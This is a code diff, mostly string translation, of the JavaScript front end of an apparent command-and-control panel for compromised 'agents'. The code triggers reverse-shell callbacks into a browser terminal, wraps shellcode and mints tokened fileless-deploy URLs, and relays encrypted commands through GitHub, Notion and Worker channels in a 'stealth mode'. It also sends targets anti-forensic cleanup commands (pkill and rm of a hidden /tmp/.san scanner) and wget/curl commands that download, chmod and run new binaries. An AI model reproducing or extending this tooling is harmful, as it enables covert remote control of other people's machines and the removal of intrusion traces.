   const g = id => document.getElementById(id)?.value?.trim() || "";
@@ -2150,7 +2150,7 @@ async function bldSave() {
     return false;
   }
   toast(d.github_repo_synced
-    ? "已保存，并把备用仓库加入了 Settings 扫描列表"
+    ? "Saved, and the backup repository was added to the Settings scan list"
     : "Builder config saved", "success");
   const cfgR = await fetch("/api/builder/config").catch(() => null);
   if (cfgR && cfgR.ok) {
@@ -2184,7 +2184,7 @@ async function bldRefreshStatus() {
   if (!r || !r.ok) {
     _bldStatusFails += 1;
     if (_bldStatusFails === 3) {
-      toast("编包状态连续拉失败，编译可能还在跑，也可能会话已断。请看日志或重新登录。", "error");
+      toast("Fetching the build status keeps failing; the build may still be running, or the session dropped. Check the log or sign in again.", "error");
     }
     return;
   }
@@ -2264,7 +2264,7 @@ function bldCopyText(id) {
     el.select(); document.execCommand("copy");
   }
   const btn = document.getElementById(id + "-copy");
-  if (btn) { const old = btn.textContent; btn.textContent = "✅ 已复制"; setTimeout(() => btn.textContent = old, 1200); }
+  if (btn) { const old = btn.textContent; btn.textContent = "✅ Copied"; setTimeout(() => btn.textContent = old, 1200); }
 }
 
 // Mode A — agent fileless deploy: server mints a tokened fetch URL and wraps
@@ -2285,7 +2285,7 @@ async function bldFilelessGen() {
   if (copy) copy.style.display = "inline-block";
   if (info) {
     const mb = (d.size / 1048576).toFixed(1);
-    info.textContent = `✓ ${mb} MB · 令牌 ${d.ttl_hours}h 内有效`;
+    info.textContent = `✓ ${mb} MB · token valid for ${d.ttl_hours}h`;
   }
 }
 
@@ -2320,11 +2320,11 @@ function bldScGen() {
   const copy  = document.getElementById("bld-sc-copy");
   const bytes = bldParseShellcode(input ? input.value : "");
   if (!bytes || !bytes.length) {
-    if (info) info.textContent = "❌ 无法解析（支持 \\xNN / hex / base64）";
+    if (info) info.textContent = "❌ Cannot parse (\\xNN / hex / base64 supported)";
     return;
   }
   if (bytes.length > 1024 * 1024) {
-    if (info) info.textContent = "❌ 过大（>1MB）— shellcode 应为几百字节";
+    if (info) info.textContent = "❌ Too large (>1MB) — shellcode should be a few hundred bytes";
     return;
   }
   let b64 = "";
@@ -2342,7 +2342,7 @@ function bldScGen() {
   );
   cmd.style.display = "block";
   if (copy) copy.style.display = "inline-block";
-  if (info) info.textContent = `✓ ${bytes.length} 字节 shellcode`;
+  if (info) info.textContent = `✓ ${bytes.length} bytes of shellcode`;
 }
 
 // Harmless demo: build "PWNED\n" on the stack, write(1, rsp, 6), exit(0).
@@ -2373,7 +2373,7 @@ async function loadSettings() {
     const el = document.getElementById("s-password");
     if (el) {
       el.value = "";
-      el.placeholder = d.password_set ? "已设置，留空=沿用；填 - 清空" : "解密 Agent 回包 / 加密下发指令";
+      el.placeholder = d.password_set ? "Set; leave empty to reuse; enter - to clear" : "Decrypts Agent replies / encrypts issued commands";
     }
   }
   document.getElementById("s-poll").value     = d.poll_interval || 30;
@@ -2381,12 +2381,12 @@ async function loadSettings() {
   document.getElementById("s-webpwd").value   = "";
   { const cur = document.getElementById("s-web-current");
     if (cur) cur.textContent = d.web_username
-      ? `当前登录用户：${d.web_username}（密码已设置，不回显）`
-      : "当前登录：未设置";}
+      ? `Signed in as: ${d.web_username} (password set, never echoed)`
+      : "Signed in as: not set";}
   { const ap = document.getElementById("s-always-poll");
     if (ap) ap.textContent = d.always_poll
-      ? "后台持续扫描：已开启（C2_ALWAYS_POLL=1）。浏览器关掉也不会停扫。"
-      : "后台持续扫描：未开 C2_ALWAYS_POLL。本页开着（SSE 连着）会继续扫；关掉浏览器约 90 秒后停扫。实验室建议部署时打开 C2_ALWAYS_POLL=1。";}
+      ? "Background scanning: on (C2_ALWAYS_POLL=1). It keeps scanning after the browser closes."
+      : "Background scanning: C2_ALWAYS_POLL is off. Scanning continues while this page is open (SSE connected) and stops about 90s after the browser closes. For a lab, set C2_ALWAYS_POLL=1 at deploy time.";}
   { const st = document.getElementById("s-stale");
     if (st) st.value = d.stale_days || 7;}
   { const wu = document.getElementById("s-worker-urls");
@@ -2395,13 +2395,13 @@ async function loadSettings() {
     if (wu) wu.value = d.worker_urls || "";
     if (ws) {
       ws.value = "";
-      ws.placeholder = d.worker_secret_set ? "已设置，留空=沿用" : "中继共享密钥";
+      ws.placeholder = d.worker_secret_set ? "Set; leave empty to reuse" : "Relay shared secret";
     }
     if (wp) wp.value = d.worker_path || "";}
   document.getElementById("s-webuser").value  = d.web_username || "";
   _repos = d.github_repos || [];
   renderRepos();
-  // Tokens: GET 不再回传全文，只用 last-4 提示；新加的才带 full
+  // Tokens: GET no longer returns the full value, only a last-4 hint; only newly added ones carry full
   _tokenItems = (d.github_token_hints || []).map((h, i) => ({hint: h, full: null, idx: i}));
   _tokenCountAtLoad = d.github_token_count || _tokenItems.length;
   renderTokens();
@@ -2409,7 +2409,7 @@ async function loadSettings() {
   const nEl = document.getElementById("s-notion-token");
   if (nEl) {
     nEl.value = "";
-    nEl.placeholder = _notionTokenSet ? "已设置，留空=沿用；填 - 清空" : "ntn_… (Internal Integration Token)";
+    nEl.placeholder = _notionTokenSet ? "Set; leave empty to reuse; enter - to clear" : "ntn_… (Internal Integration Token)";
   }
   _notionDBs = d.notion_databases || [];
   renderNotionDBs();
@@ -2417,13 +2417,13 @@ async function loadSettings() {
     const el = document.getElementById("settings-status");
     if (el && d.worker_discovery_blocked) {
       el.style.color = "var(--red)";
-      el.textContent = "⚠ Worker 已配置但控制器解密密码为空：主通道（Worker）发现已跳过，双通道无法合流。请填写解密密码。";
+      el.textContent = "⚠ The Worker is configured but the controller decryption password is empty: primary-channel (Worker) discovery was skipped and the dual channel cannot merge. Enter the decryption password.";
     } else if (el && d.github_token_from_builder) {
       el.style.color = "var(--accent)";
-      el.textContent = "ℹ Settings 未填 GitHub Token，扫描备用通道时沿用了 Builder 的 PAT。建议在 Settings 也填一份。";
+      el.textContent = "ℹ Settings has no GitHub Token, so the Builder PAT was reused when scanning the backup channel. Consider adding one in Settings too.";
     } else if (el && d.github_repos_from_builder) {
       el.style.color = "var(--accent)";
-      el.textContent = "ℹ Builder 的备用仓库尚未写入 Settings 列表，后台已按该仓库扫描。保存 Builder 或点「保存并连接」会自动补上。";
+      el.textContent = "ℹ The Builder backup repository is not yet in the Settings list; the background scan already used it. Saving Builder or clicking Save and connect adds it automatically.";
     }
   }
   // WS Shell controller address (persisted across sessions)
@@ -2534,7 +2534,7 @@ function removeRepo(r) { _repos = _repos.filter(x => x !== r); renderRepos(); }
 
 async function saveSettings() {
   if (!_settingsReady) {
-    toast("设置尚未加载完，请稍后再保存（避免把仓库列表写成空）", "error");
+    toast("Settings have not finished loading; save again in a moment (otherwise the repository list is written empty)", "error");
     return false;
   }
   const addToks = _tokenItems.filter(t => t.full).map(t => t.full);
@@ -2577,11 +2577,12 @@ async function saveSettings() {
     el.textContent  = "✓ Saved. Refreshing agents…";
     toast("Settings saved", "success");
     await loadSettings();
-    const blocked = el && (el.textContent || "").includes("Worker 已配置");
+    // Match on the warning marker, not on prose that translation may reword.
+    const blocked = el && (el.textContent || "").includes("⚠ The Worker is configured");
     await refreshAgents();
     if (el && blocked) {
       el.style.color = "var(--red)";
-      el.textContent = "⚠ Worker 已配置但控制器解密密码为空：主通道（Worker）发现已跳过，双通道无法合流。请填写解密密码。";
+      el.textContent = "⚠ The Worker is configured but the controller decryption password is empty: primary-channel (Worker) discovery was skipped and the dual channel cannot merge. Enter the decryption password.";
     } else if (el) {
       el.textContent = "✓ Saved.";
     }
@@ -2596,7 +2597,7 @@ async function saveSettings() {
 async function refreshAgents() {
   const btn = document.getElementById
     ? document.querySelector('[onclick="refreshAgents()"]') : null;
-  if (btn) { btn.disabled = true; btn.textContent = "🔄 刷新中…"; }
+  if (btn) { btn.disabled = true; btn.textContent = "🔄 Refreshing…"; }
   S.agentsLoading = true;
   renderAgents();   // skeleton while the refresh round-trips
   try {
@@ -2608,7 +2609,7 @@ async function refreshAgents() {
     renderAgents();
     loadStats();
     if ((d.warnings || []).includes("worker_discovery_skipped_no_c2_password")) {
-      toast("Worker 已配但解密密码为空，主通道发现已跳过。请到 Settings 填写控制器解密密码。", "error");
+      toast("The Worker is configured but the decryption password is empty, so primary-channel discovery was skipped. Set the controller decryption password in Settings.", "error");
     } else {
       toast(`${S.agents.length} agent(s) found`, "success");
     }
@@ -2617,7 +2618,7 @@ async function refreshAgents() {
     renderAgents();
     toast("Refresh failed", "error");
   } finally {
-    if (btn) { btn.disabled = false; btn.textContent = "🔄 刷新列表"; }
+    if (btn) { btn.disabled = false; btn.textContent = "🔄 Refresh list"; }
   }
 }
 
@@ -2641,9 +2642,9 @@ async function loadStats() {
     _setText("kpi-online", d.agents_online ?? "–");
     _setText("kpi-online-delta", `${d.agents_idle ?? 0} idle · ${d.agents_offline ?? 0} offline`);
     _setText("kpi-msgs", d.messages_24h ?? "–");
-    _setText("kpi-msgs-delta", `共 ${d.messages_total ?? 0} 条消息`);
+    _setText("kpi-msgs-delta", `${d.messages_total ?? 0} messages`);
     _setText("kpi-cmds", d.commands_24h ?? "–");
-    _setText("kpi-cmds-delta", `已索引文件 ${d.files_total ?? 0} 个`);
+    _setText("kpi-cmds-delta", `${d.files_total ?? 0} files indexed`);
   } catch { /* stats are cosmetic — never block the UI */ }
 }
 
@@ -2652,10 +2653,10 @@ function relTime(ts) {
   const t = new Date(ts).getTime();
   if (isNaN(t)) return "";
   const s = Math.floor((Date.now() - t) / 1000);
-  if (s < 0)    return "刚刚";
-  if (s < 60)   return `${s} 秒前`;
-  if (s < 3600) return `${Math.floor(s / 60)} 分钟前`;
-  if (s < 86400) return `${Math.floor(s / 3600)} 小时前`;
+  if (s < 0)    return "just now";
+  if (s < 60)   return `${s}s ago`;
+  if (s < 3600) return `${Math.floor(s / 60)} min ago`;
+  if (s < 86400) return `${Math.floor(s / 3600)} h ago`;
   return new Date(ts).toLocaleDateString();
 }
 
@@ -2687,7 +2688,7 @@ async function loadActivity() {
     const d   = await r.json();
     const es  = d.entries || [];
     if (!es.length) {
-      tl.innerHTML = '<div class="activity-empty">暂无操作记录 — 配置通道并开始操作后，这里会显示时间线。</div>';
+      tl.innerHTML = '<div class="activity-empty">No activity yet — configure a channel and start working, and the timeline appears here.</div>';
       return;
     }
     tl.innerHTML = es.map(e => {
@@ -2707,12 +2708,12 @@ async function loadActivity() {
         </div>`;
     }).join("");
   } catch {
-    tl.innerHTML = '<div class="activity-empty">活动加载失败</div>';
+    tl.innerHTML = '<div class="activity-empty">Failed to load activity</div>';
   }
 }
 
 function openAudit() {
-  toast("审计日志见 FORANG 审计面板", "info"); return;
+  toast("See the FORANG audit panel for the audit log", "info"); return;
   switchTab("settings");
   const d = document.getElementById("audit-section");
   if (d) {
@@ -2857,7 +2858,7 @@ async function loadVersion() {
     const body = await r.json();
     S.agents = Array.isArray(body) ? body : (body.agents || []);
     if ((body.warnings || []).includes("worker_discovery_skipped_no_c2_password")) {
-      toast("Worker 已配但解密密码为空，主通道发现已跳过。请到 Settings 填写控制器解密密码。", "error");
+      toast("The Worker is configured but the decryption password is empty, so primary-channel discovery was skipped. Set the controller decryption password in Settings.", "error");
     }
   } catch {
     S.agents = [];
@@ -3215,8 +3216,8 @@ async function loadReport() {
     if (!r.ok) { el.innerHTML = `<div style="color:var(--red);padding:20px">Error ${r.status}: ${r.statusText}</div>`; return; }
     const text = await r.text();
     if (!text.trim()) {
-      // 隐形模式：会话过期时 API 返回 200 空白 —— 引导重新登录而不是抛 JSON 错误
-      el.innerHTML = `<div style="color:var(--yellow);padding:20px">会话已过期（响应为空）。请用 <code>?login=用户名&amp;pass=密码</code> 重新登录后刷新。</div>`;
+      // Stealth mode: an expired session returns an empty 200 — guide the user to sign in again instead of raising a JSON error
+      el.innerHTML = `<div style="color:var(--yellow);padding:20px">Session expired (empty response). Sign in again with <code>?login=USER&amp;pass=PASSWORD</code>, then refresh.</div>`;
       return;
     }
     _reportData = JSON.parse(text);
@@ -3304,7 +3305,7 @@ function renderReport(d) {
     ["Privilege", `<span class="${a.privilege==="root"?"rpt-root":"rpt-user"}">${esc(a.privilege||"?")}</span>`],
     ["Kernel",   esc(a.kernel || "?")],
     ["Arch",     esc(a.arch || "?")],
-    ["Version",  esc(a.version || "?"), a.release_id ? ` <span class="rpt-ver-rel" title="发布标识">${esc(a.release_id)}</span>` : ""],
+    ["Version",  esc(a.version || "?"), a.release_id ? ` <span class="rpt-ver-rel" title="Release tag">${esc(a.release_id)}</span>` : ""],
     ["Last Seen", esc(a.last_seen || "?")],
     ["Library",  `<code style="font-size:11px">${esc(d.library_dir||"")}</code>`],
   ];
@@ -3442,8 +3443,8 @@ const WSSHELL = {
     pollTimer: null,
     statusTimer: null,
     connected: false,
-    boundAgent: null,   // 反弹会话所属 agent —— 切换 agent 时据此断开，屏幕上的终端永远属于当前选中项
-    expectOpen: false,  // 只有点了「触发连接」才接 xterm；禁止凭旧 bound 自动连
+    boundAgent: null,   // agent owning the reverse-shell session — disconnect on agent switch, so the terminal always belongs to the selected agent
+    expectOpen: false,  // attach xterm only after "Trigger connect"; never auto-connect from a stale bound
     _disconnectCount: 0,
     _resizeObs: null,
     _listenersAttached: false,
@@ -3472,7 +3473,7 @@ function _wsshellUpdateToolbar(backendActive, connected, waiting) {
     const closeBtn   = document.getElementById("wsshell-close-btn");
     if (startBtn)    startBtn.style.display   = (!connected && !waiting) ? "inline-flex" : "none";
     if (stopBtn)     stopBtn.style.display    = backendActive ? "inline-flex" : "none";
-    // cliws 是一次性配对：未在会话中就允许点「启动目标端反弹」，它会先重建桥接
+    // cliws pairs once: "Start the target-side callback" is allowed outside a session and rebuilds the bridge first
     if (connectBtn)  connectBtn.style.display = (!connected && !waiting) ? "inline-flex" : "none";
     if (closeBtn)    closeBtn.style.display   = connected ? "inline-flex" : "none";
 }
@@ -3494,7 +3495,7 @@ function _wsshellUpdateTmuxBar(tmuxSession, attachCmd) {
 async function wsshellStartBackend() {
     const ip   = (document.getElementById("wsshell-ip")?.value   || "").trim();
     const port = (document.getElementById("wsshell-port")?.value || "7337").trim();
-    if (!ip) { toast("请填写控制端 IP", "error"); return; }
+    if (!ip) { toast("Enter the controller IP", "error"); return; }
 
     try {
         await fetch("/api/settings", {
@@ -3507,14 +3508,14 @@ async function wsshellStartBackend() {
             body: JSON.stringify({ controller_ip: ip, controller_port: port }),
         });
         const d = await r.json();
-        if (d.error) { toast("启动失败: " + d.error, "error"); return; }
+        if (d.error) { toast("Start failed: " + d.error, "error"); return; }
 
-        toast(`cliws 已启动（端口 ${d.port}）`, "success");
-        _wsshellSetStatus("● 运行中", "#2ecc71");
+        toast(`cliws started (port ${d.port})`, "success");
+        _wsshellSetStatus("● Running", "#2ecc71");
         _wsshellUpdateToolbar(true, false, false);
         _wsshellUpdateTmuxBar(d.tmux_session, d.attach_cmd);
     } catch (e) {
-        toast("启动失败: " + (e.message || "网络错误"), "error");
+        toast("Start failed: " + (e.message || "network error"), "error");
     }
 }
 
@@ -3524,7 +3525,7 @@ async function wsshellStopBackend() {
         method: "POST", headers: { "Content-Type": "application/json" },
         body: JSON.stringify({ agent_id: agentId }),
     }).catch(() => {});
-    toast("cliws 已停止", "info");
+    toast("cliws stopped", "info");
     _wsshellOnStopped();
 }
 
@@ -3538,15 +3539,15 @@ async function wsshellSaveConfig() {
         method: "POST", headers: { "Content-Type": "application/json" },
         body: JSON.stringify(payload),
     });
-    if (!r.ok) { toast("WS Shell 配置保存失败", "error"); return; }
-    toast("WS Shell 配置已保存", "success");
+    if (!r.ok) { toast("Failed to save the WS Shell config", "error"); return; }
+    toast("WS Shell config saved", "success");
     wsshellRefreshStatus();
 }
 
 function _wsshellBoundMatches(d) {
   if (!S.selectedAgent) return false;
   const bound = (d && d.bound_agent_id) || WSSHELL.boundAgent;
-  if (!bound) return true; // 重启后 hydrate 的孤儿会话：允许接回
+  if (!bound) return true; // orphan session hydrated after a restart: allow re-attaching
   if (S.selectedAgent.id === bound) return true;
   const sibs = new Set([
     ...(S.selectedAgent.sibling_ids || []),
@@ -3563,13 +3564,13 @@ async function wsshellRefreshStatus() {
         if (d.active) {
             const mine = !d.bound_agent_id || _wsshellBoundMatches(d);
             _wsshellSetStatus(
-              WSSHELL.connected ? "● 已连接"
-                : (mine ? "● 运行中" : "● 运行中（绑的是其他 agent）"),
+              WSSHELL.connected ? "● Connected"
+                : (mine ? "● Running" : "● Running (bound to another agent)"),
               WSSHELL.connected ? "#2ecc71" : "#2ecc71");
             _wsshellUpdateToolbar(true, WSSHELL.connected, false);
             _wsshellUpdateTmuxBar(d.tmux_session, d.attach_cmd);
         } else {
-            _wsshellSetStatus("● 已停止", "var(--text-2)");
+            _wsshellSetStatus("● Stopped", "var(--text-2)");
             _wsshellUpdateToolbar(false, false, false);
             _wsshellUpdateTmuxBar(null, null);
         }
@@ -3577,13 +3578,13 @@ async function wsshellRefreshStatus() {
 }
 
 async function wsshellConnect() {
-    if (!S.selectedAgent) { toast("先选择 Agent", "error"); return; }
+    if (!S.selectedAgent) { toast("Select an Agent first", "error"); return; }
     if (!(await _wsshellHydrateConfig())) {
-        toast("请填写控制端 IP", "error"); return;
+        toast("Enter the controller IP", "error"); return;
     }
     const ip   = (document.getElementById("wsshell-ip")?.value   || "").trim();
     const port = (document.getElementById("wsshell-port")?.value || "7337").trim();
-    if (!ip) { toast("请填写控制端 IP", "error"); return; }
+    if (!ip) { toast("Enter the controller IP", "error"); return; }
 
     try {
         const r = await fetch("/api/wsshell/connect", {
@@ -3595,21 +3596,21 @@ async function wsshellConnect() {
             }),
         });
         const d = await r.json();
-        if (d.error) { toast("连接失败: " + d.error, "error"); return; }
+        if (d.error) { toast("Connection failed: " + d.error, "error"); return; }
 
         WSSHELL.boundAgent = S.selectedAgent.id;
         WSSHELL.expectOpen = true;
         const waitText = document.getElementById("wsshell-waiting-text");
-        if (waitText) waitText.textContent = `等待 ${agentTag()} 反弹连接…`;
-        toast(`已重建桥接并下发反弹给 ${agentTag()}，等待连接…`, "success");
-        _wsshellSetStatus("● 等待连接", "#f39c12");
+        if (waitText) waitText.textContent = `Waiting for ${agentTag()} to call back…`;
+        toast(`Bridge rebuilt and the callback was issued to ${agentTag()}; waiting for the connection…`, "success");
+        _wsshellSetStatus("● Awaiting connection", "#f39c12");
         _wsshellUpdateToolbar(true, false, true);
         if (d.tmux_session) _wsshellUpdateTmuxBar(d.tmux_session, d.attach_cmd);
         document.getElementById("wsshell-waiting").style.display = "flex";
         document.getElementById("wsshell-term-wrap").style.display = "none";
         _wsshellStartPoll();
     } catch (e) {
-        toast("连接失败: " + (e.message || "网络错误"), "error");
+        toast("Connection failed: " + (e.message || "network error"), "error");
     }
 }
 
@@ -3651,15 +3652,15 @@ function _wsshellOpenTerminal() {
     if (!_xtermReady) {
         _loadXterm().then(() => _wsshellOpenTerminal()).catch(e => {
             document.getElementById("wsshell-waiting").innerHTML =
-                `<div style="color:#e74c3c;font-size:13px">❌ 终端库加载失败: ${e.message}</div>`;
+                `<div style="color:#e74c3c;font-size:13px">❌ Failed to load the terminal library: ${e.message}</div>`;
         });
         return;
     }
 
     clearInterval(WSSHELL.pollTimer);
     WSSHELL.connected = true;
-    _wsshellSetStatus("● 已连接", "#2ecc71");
-    _wsshellUpdateToolbar(true, true, false);   // show ✖断开, hide ⚡触发连接
+    _wsshellSetStatus("● Connected", "#2ecc71");
+    _wsshellUpdateToolbar(true, true, false);   // show ✖Disconnect, hide ⚡Trigger connect
 
     document.getElementById("wsshell-waiting").style.display = "none";
     document.getElementById("wsshell-term-wrap").style.display = "flex";
@@ -3714,7 +3715,7 @@ function _wsshellOpenTerminal() {
     };
 
     ws.onclose = () => { if (WSSHELL.connected) _wsshellOnAgentDisconnect(); };
-    ws.onerror = () => { _wsshellSetStatus("● 连接错误", "#e74c3c"); };
+    ws.onerror = () => { _wsshellSetStatus("● Connection error", "#e74c3c"); };
 
     // Keyboard input → WS → agent PTY
     term.onData(data => {
@@ -3753,7 +3754,7 @@ function _wsshellOpenTerminal() {
         ta.focus(); ta.select();
         try { document.execCommand("copy"); } catch {}
         document.body.removeChild(ta);
-        toast("已复制", "success");
+        toast("Copied", "success");
     }
 
     // Floating paste box for HTTP context (no navigator.clipboard.readText)
@@ -3762,7 +3763,7 @@ function _wsshellOpenTerminal() {
         if (box) { box.focus(); return; }
         box = document.createElement("textarea");
         box.id = "wsshell-paste-box";
-        box.placeholder = "粘贴到此处 (Ctrl+V)，然后 Enter 发送 / Esc 取消";
+        box.placeholder = "Paste here (Ctrl+V), then Enter to send / Esc to cancel";
         box.rows = 3;
         box.style.cssText = [
             "position:fixed","bottom:120px","right:24px",
@@ -3867,7 +3868,7 @@ function _wsshellOnAgentDisconnect() {
     const backBtn = document.getElementById("wsshell-back-btn");
     if (backBtn) backBtn.style.display = "none";
     if (WSSHELL.term) {
-        WSSHELL.term.writeln("\r\n\x1b[33m[WS Shell: 已断开]\x1b[0m");
+        WSSHELL.term.writeln("\r\n\x1b[33m[WS Shell: disconnected]\x1b[0m");
     }
     wsshellLoadHistorySessions();
     // Refresh backend status — cliws may still be running, ready for next agent
@@ -3879,7 +3880,7 @@ function _wsshellOnAgentDisconnect() {
 function _wsshellOnStopped() {
     // cliws backend itself has stopped
     _wsshellOnAgentDisconnect();
-    _wsshellSetStatus("● 已停止", "var(--text-2)");
+    _wsshellSetStatus("● Stopped", "var(--text-2)");
     _wsshellUpdateToolbar(false, false, false);
     _wsshellUpdateTmuxBar(null, null);
 }
@@ -3892,7 +3893,7 @@ async function wsshellClose() {
         body: JSON.stringify({ agent_id: S.selectedAgent.id }),
     }).catch(() => {});
     _wsshellOnAgentDisconnect();
-    toast("已断开 Agent 连接，cliws 仍在运行", "success");
+    toast("Agent disconnected; cliws is still running", "success");
 }
 
 async function wsshellForceClose() {
@@ -3912,12 +3913,12 @@ async function wsshellLoadHistorySessions() {
         const rows = await r.json();
         const sel = document.getElementById("wsshell-sessions");
         if (!sel) return;
-        sel.innerHTML = '<option value="">-- 选择会话查看记录 --</option>';
+        sel.innerHTML = '<option value="">-- select a session to view its record --</option>';
         for (const s of rows) {
             const opt = document.createElement("option");
             opt.value = s.session_id;
             const dt = s.started_at?.substring(0, 16).replace("T", " ") || "?";
-            const end = s.ended_at?.substring(11, 16) || "进行中";
+            const end = s.ended_at?.substring(11, 16) || "in progress";
             opt.textContent = `${dt} → ${end} (${Math.round((s.bytes||0)/1024)}KB)`;
             sel.appendChild(opt);
         }
@@ -3938,8 +3939,8 @@ async function wsshellLoadSession(sessionId) {
     try {
         const r = await fetch(`/api/wspty/session/${sessionId}?agent_id=${encodeURIComponent(S.selectedAgent?.id || "")}`);
         const d = await r.json();
-        // PTY 原始流含转义序列（如 bracketed-paste 的 ESC[?2004h/l）——
-        // 纯文本查看器里显示为乱码，也污染 AI agent 读取，统一剥离。
+        // The raw PTY stream carries escape sequences (e.g. bracketed-paste ESC[?2004h/l) —
+        // they render as garbage in a plain-text viewer and pollute AI agent reads, so strip them uniformly.
         const ESC = String.fromCharCode(27);
         const clean = (d.content || "(empty)")
             .split(ESC + "[?2004h").join("")          // bracketed paste on
@@ -3993,34 +3994,34 @@ function _wsshellOnTabActive() {
     _loadXterm().catch(e => console.warn("xterm preload failed:", e));
     wsshellRefreshStatus();
     _wsshellHydrateConfig();
-    // 只有用户刚点了「触发连接」才接 xterm。cliws `-b` 是一次性配对，
-    // 凭旧 bound 自动打开会连上但无数据。
+    // Attach xterm only right after the user clicks "Trigger connect". cliws `-b` pairs once, so
+    // auto-opening from a stale bound connects but yields no data.
     if (WSSHELL.expectOpen && !WSSHELL.connected) {
         _wsshellStartPoll();
     }
 }
 
-// ── 目标机痕迹清理（走加密命令通道，无需活跃 WS Shell）────────────────────
-// 经 Agent 轮询执行，通常 15–30 秒内生效；结果回显在终端。
+// ── Target-side trace cleanup (over the encrypted command channel, no live WS Shell needed) ──
+// Runs through Agent polling and takes effect in about 15–30s; the result echoes in the terminal.
 
 const SWEEP_CMDS = {
-    // fscan 是额外下载的二进制（/tmp/.san）——杀进程+删文件
+    // fscan is a separately downloaded binary (/tmp/.san) — kill the process and delete the file
     scan:   "pkill -f '/tmp/.san' 2>/dev/null; sleep 1; rm -f /tmp/.san; echo '[scan] cleaned'",
-    // 隧道目标端是 Agent 内置节点（纯内存，无文件）——优雅停止命令；
-    // 旧版 pkill /tmp/.netd 是 Go stowaway 时代死命令，已废弃
+    // The tunnel target is a built-in Agent node (memory only, no files) — send a graceful stop;
+    // the old pkill /tmp/.netd is a dead command from the Go stowaway era and is deprecated
     tunnel: "tunnel:close",
 };
 
 function agentSweep(type) {
-    if (!S.selectedAgent) { toast("请先在左侧选择 agent", "error"); return; }
+    if (!S.selectedAgent) { toast("Select an agent on the left first", "error"); return; }
     const cmd = SWEEP_CMDS[type];
     if (!cmd) return;
-    const labels = { scan: "扫描器 fscan (/tmp/.san，杀进程+删文件)", tunnel: "内置隧道节点（优雅停止，无文件可清）" };
-    if (!confirm(`确认清理 ${agentTag()} 上的 ${labels[type]}？\n\n通过加密命令通道下发，约 15–30 秒生效，结果回显在终端。`)) return;
+    const labels = { scan: "fscan scanner (/tmp/.san — kill the process and delete the file)", tunnel: "built-in tunnel node (stops gracefully, no files to clean)" };
+    if (!confirm(`Clean up ${labels[type]} on ${agentTag()}?\n\nSent over the encrypted command channel; it takes effect in about 15–30s and the result appears in the terminal.`)) return;
     sendRaw(cmd).then(d => {
-        if (!d || !d.ok) toast("清理命令发送失败: " + (d && d.error || ""), "error");
-        else toast(`已发送清理命令 ${agentTag()} · ${labels[type]}`, "success");
-    }).catch(e => toast("清理命令发送失败: " + (e.message || ""), "error"));
+        if (!d || !d.ok) toast("Failed to send the cleanup command: " + (d && d.error || ""), "error");
+        else toast(`Cleanup command sent to ${agentTag()} · ${labels[type]}`, "success");
+    }).catch(e => toast("Failed to send the cleanup command: " + (e.message || ""), "error"));
 }
 
 function _upgStatus(msg, color) {
@@ -4029,12 +4030,12 @@ function _upgStatus(msg, color) {
 }
 
 async function upgDownloadAndUpgrade() {
-  if (!S.selectedAgent) { toast("先选择 agent", "error"); return; }
+  if (!S.selectedAgent) { toast("Select an agent first", "error"); return; }
   const url      = (document.getElementById("upg-url")?.value || "").trim();
   const savePath = (document.getElementById("upg-dest-path")?.value || "/tmp/.agent_upg").trim();
-  if (!url) { toast("请输入新二进制的 URL", "error"); return; }
+  if (!url) { toast("Enter the URL of the new binary", "error"); return; }
   if (!url.startsWith("http://") && !url.startsWith("https://")) {
-    toast("URL 必须以 http:// 或 https:// 开头", "error"); return;
+    toast("The URL must start with http:// or https://", "error"); return;
   }
 
   // Persist values silently
@@ -4051,65 +4052,65 @@ async function upgDownloadAndUpgrade() {
   // Single-quoted URL and path to handle special characters
   const dlCmd = `wget -qO '${savePath}' '${url}' 2>/dev/null || curl -fsSo '${savePath}' '${url}' 2>/dev/null; [ -s '${savePath}' ] && echo __DL_OK__ || echo __DL_FAIL__`;
 
-  _upgStatus("⏳ 步骤 1/3：发送下载命令…", "var(--text-2)");
+  _upgStatus("⏳ Step 1/3: sending the download command…", "var(--text-2)");
   const r1 = await fetch("/api/command", {
     method: "POST",
     headers: { "Content-Type": "application/json" },
     body: JSON.stringify({ agent_id: agentId, command: dlCmd })
   });
   const d1 = await r1.json();
-  if (!r1.ok || d1.error) { _upgStatus("命令发送失败: " + (d1.error || r1.status), "#e74c3c"); return; }
+  if (!r1.ok || d1.error) { _upgStatus("Failed to send the command: " + (d1.error || r1.status), "#e74c3c"); return; }
 
   const cmdId = d1.command_id;
-  _upgStatus("⏳ 步骤 1/3：等待 agent 下载文件（最多 120s）…", "var(--text-2)");
+  _upgStatus("⏳ Step 1/3: waiting for the agent to download the file (up to 120s)…", "var(--text-2)");
 
   // Poll for download result
   const dlResult = await _upgPollResponse(agentId, cmdId, 120);
-  if (!dlResult) { _upgStatus("❌ 等待超时，agent 未响应（网络问题？）", "#e74c3c"); return; }
+  if (!dlResult) { _upgStatus("❌ Timed out waiting; the agent did not respond (network problem?)", "#e74c3c"); return; }
   if (dlResult.includes("__DL_FAIL__") || !dlResult.includes("__DL_OK__")) {
-    _upgStatus("❌ 下载失败：" + dlResult.replace(/__DL_(OK|FAIL)__/g,"").trim().substring(0, 100), "#e74c3c"); return;
+    _upgStatus("❌ Download failed: " + dlResult.replace(/__DL_(OK|FAIL)__/g,"").trim().substring(0, 100), "#e74c3c"); return;
   }
 
   // Step 2: chmod +x
-  _upgStatus("⏳ 步骤 2/3：设置可执行权限…", "var(--text-2)");
+  _upgStatus("⏳ Step 2/3: setting the executable permission…", "var(--text-2)");
   const r2 = await fetch("/api/command", {
     method: "POST",
     headers: { "Content-Type": "application/json" },
     body: JSON.stringify({ agent_id: agentId, command: `chmod +x '${savePath}'` })
   });
   const d2 = await r2.json().catch(() => ({}));
-  if (!r2.ok || d2.error) { _upgStatus("chmod 发送失败: " + (d2.error || r2.status), "#e74c3c"); return; }
+  if (!r2.ok || d2.error) { _upgStatus("Failed to send chmod: " + (d2.error || r2.status), "#e74c3c"); return; }
   if (d2.command_id) {
-    const chmodOut = await _upgPollResponse(agentId, d2.command_id, 60, "步骤 2/3：等待 chmod");
+    const chmodOut = await _upgPollResponse(agentId, d2.command_id, 60, "Step 2/3: waiting for chmod");
     if (chmodOut && /error|fail|permission denied/i.test(chmodOut)) {
-      _upgStatus("❌ chmod 失败：" + chmodOut.substring(0, 160), "#e74c3c"); return;
+      _upgStatus("❌ chmod failed: " + chmodOut.substring(0, 160), "#e74c3c"); return;
     }
   }
 
-  // Step 3: upgrade — wait for agent 回显，不要先报成功
-  _upgStatus("⏳ 步骤 3/3：发送 upgrade 命令…", "var(--text-2)");
